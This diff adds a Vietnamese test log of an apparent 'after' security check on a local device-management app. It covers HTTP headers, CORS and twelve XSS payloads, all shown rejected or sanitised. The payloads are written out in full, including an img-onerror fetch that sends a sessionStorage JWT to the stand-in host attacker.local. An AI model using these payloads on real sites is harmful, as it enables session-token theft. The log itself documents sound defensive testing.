@@ -1,0 +1,72 @@
+================================================================================
+[AFTER] KẾT QUẢ THỰC NGHIỆM 12 PAYLOAD XSS, HEADERS & CORS TRÊN THIETBI247
+Thời gian chạy: 2026-12-18T13:02:36.914Z
+Backend API   : http://localhost:8081/thietbi247/api
+Frontend UI   : http://localhost:5173
+================================================================================
+
+--- [1] KIỂM TRA HTTP SECURITY HEADERS (GET /api/admin/device -> HTTP 200) ---
+  content-security-policy: default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data: https://res.cloudinary.com https:; connect-src 'self' http://localhost:8081 http://localhost:5173; frame-src https://www.google.com; frame-ancestors 'none'; object-src 'none'; base-uri 'self'; form-action 'self'
+  x-frame-options: DENY
+  x-content-type-options: nosniff
+  referrer-policy: strict-origin-when-cross-origin
+  permissions-policy: geolocation=(), microphone=(), camera=(), payment=(), usb=()
+  cross-origin-resource-policy: same-site
+  cache-control: no-store, no-cache, must-revalidate, max-age=0
+
+--- [2] KIỂM TRA CHÍNH SÁCH CORS PREFLIGHT ---
+  Header lạ (X-Custom-Attacker-Header) : HTTP 403 | Allow-Headers: (blocked)
+  Origin lạ (https://evil-attacker...) : HTTP 403 | Allow-Origin : (blocked)
+
+--- [3] ĐĂNG NHẬP TÀI KHOẢN QUẢN TRỊ (admin) ---
+  POST /api/auth/token -> HTTP 200 (JWT cấp thành công, độ dài 311 ký tự)
+
+--- [4] KIỂM TRA URL ĐỘC HẠI TRONG TRƯỜNG HÌNH ẢNH THIẾT BỊ (XSS-10, XSS-11, XSS-12) ---
+  [XSS-10] Input image="JaVa\tScRiPt:alert('XSS_10_BYPASS')"
+           -> HTTP 201 | Stored productName="MacBook Pro M3" | Stored image="" | Stored desc="Laptop đồ họa hiệu năng cao"
+  [XSS-11] Input image="data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTXzExX0RBVEEnKTwvc2NyaXB0Pg=="
+           -> HTTP 201 | Stored productName="Camera Hội nghị Logitech Rally" | Stored image="" | Stored desc="Camera phòng họp trực tuyến 4K"
+  [XSS-12-URL] Input image="//evil.attacker.local/xss.svg"
+           -> HTTP 201 | Stored productName="Bộ chuyển đổi HDMI Không dây" | Stored image="" | Stored desc="Thiết bị trình chiếu không dây"
+
+--- [5] MA TRẬN KẾT QUẢ THỬ NGHIỆM PAYLOAD XSS TRÊN BÁO CÁO LỖI & THÔNG BÁO ---
+  [XSS-01] Thẻ <script> thuần (Pure Script Tag)
+           Payload gửi : <script>alert('XSS_01_SCRIPT')</script>
+           Kết quả API : HTTP 400 -> Dữ liệu lưu DB: (Bị từ chối: Invalid message request)
+  [XSS-03] Sự kiện <img src=x onerror=...> tự kích hoạt
+           Payload gửi : <img src=x onerror="alert('XSS_03_IMG_ONERROR')">
+           Kết quả API : HTTP 400 -> Dữ liệu lưu DB: (Bị từ chối: Invalid message request)
+  [XSS-04] Sự kiện đồ họa <svg/onload=...>
+           Payload gửi : <svg/onload="alert('XSS_04_SVG_ONLOAD')">
+           Kết quả API : HTTP 400 -> Dữ liệu lưu DB: (Bị từ chối: Invalid message request)
+  [XSS-06] Khung nhúng <iframe srcdoc="<script>...">
+           Payload gửi : <iframe srcdoc="<script>alert('XSS_06_IFRAME_SRCDOC')</script>"></iframe>
+           Kết quả API : HTTP 400 -> Dữ liệu lưu DB: (Bị từ chối: Invalid message request)
+  [XSS-09] Liên kết Markdown [text](javascript:...) trong ChatBot
+           Payload gửi : [Bấm vào đây để sửa lỗi](javascript:alert(sessionStorage.getItem('accessToken')))
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: [Bấm vào đây để sửa lỗi](alert(sessionStorage.getItem('accessToken')))
+  [XSS-07] Thuộc tính sự kiện chuột <a onmouseover=...>
+           Payload gửi : <a href="https://thietbi247.vn" onmouseover="alert('XSS_07_MOUSEOVER')">Di chuột xem mô tả lỗi</a>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Di chuột xem mô tả lỗi
+  [XSS-02] Văn bản tiếng Việt trộn <script> (Stored Script)
+           Payload gửi : Màn hình bị nhấp nháy <script>alert('XSS_02_STORED')</script>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Màn hình bị nhấp nháy
+  [XSS-05] Thẻ HTML5 <details open ontoggle=...> tự chạy
+           Payload gửi : <details open ontoggle="alert('XSS_05_DETAILS_ONTOGGLE')">Chi tiết lỗi nguồn</details>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Chi tiết lỗi nguồn
+  [XSS-08] Đánh cắp JWT trong sessionStorage qua <img onerror>
+           Payload gửi : Lỗi cổng sạc <img src=x onerror="fetch('http://attacker.local/steal?jwt='+sessionStorage.getItem('accessToken'))">
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Lỗi cổng sạc
+  [XSS-12] Thẻ <body onload=...> & URL tương đối giao thức //evil
+           Payload gửi : <body onload="alert('XSS_12_BODY')">Thiết bị hỏng cáp HDMI</body>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Thiết bị hỏng cáp HDMI
+
+--- [6] DỮ LIỆU THÔNG BÁO TRẢ VỀ TỪ GET /api/admin/notification/myinfo ---
+  - Notification: "Phê duyệt báo lỗi: APPROVED - Lý do: Xác nhận xử lý kiểm tra dây nguồn"
+  - Notification: "Phê duyệt mượn thiết bị: APPROVED - Lý do: Đã duyệt nhận tại phòng Lab 102"
+  - Notification: "Phê duyệt báo lỗi: APPROVED - Lý do: Tiếp nhận bảo hành tại quầy kỹ thuật"
+  - Notification: "Phê duyệt mượn thiết bị: APPROVED - Lý do: Đồng ý cấp thiết bị chú ý bảo quản"
+
+--- [7] KIỂM TRA TRÌNH DUYỆT THỰC TẾ TRÊN CHATBOT WIDGET (http://localhost:5173/) ---
+  Số lần JavaScript XSS tự động kích hoạt (window.__xssAlerts.length): 0
+  Trạng thái an toàn: 0 payload XSS nào thực thi được trên DOM.
